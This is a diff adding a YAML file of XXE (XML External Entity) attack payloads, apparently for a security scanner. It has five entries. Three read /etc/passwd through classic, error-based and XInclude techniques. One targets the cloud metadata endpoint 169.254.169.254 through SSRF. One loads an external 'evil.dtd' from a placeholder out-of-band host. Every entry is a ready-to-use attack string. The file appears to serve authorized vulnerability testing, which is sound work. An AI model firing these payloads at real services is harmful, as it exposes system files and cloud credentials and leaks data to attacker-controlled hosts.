@@ -1,0 +1,31 @@
+surface: xxe
+version: 1
+entries:
+  - id: xxe-classic-lfi
+    payload: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>'
+    context: xml
+    tags: [lfi, classic]
+    risk: read
+    expected: "root:"
+  - id: xxe-ssrf-metadata
+    payload: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]><foo>&xxe;</foo>'
+    context: xml
+    tags: [ssrf, metadata]
+    risk: read
+  - id: xxe-external-dtd-oob
+    payload: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://OOB_DOMAIN/evil.dtd">%xxe;]><foo>test</foo>'
+    context: xml
+    tags: [oob, dtd]
+    risk: oob
+  - id: xxe-error-based-lfi
+    payload: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % file SYSTEM "file:///etc/passwd"><!ENTITY % eval "<!ENTITY &#x25; error SYSTEM ''file:///nonexistent/%file;''>">%eval;%error;]><foo>x</foo>'
+    context: xml
+    tags: [error-based, lfi]
+    risk: read
+    expected: "root:"
+  - id: xxe-xinclude
+    payload: '<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>'
+    context: xml
+    tags: [xinclude, lfi]
+    risk: read
+    expected: "root:"
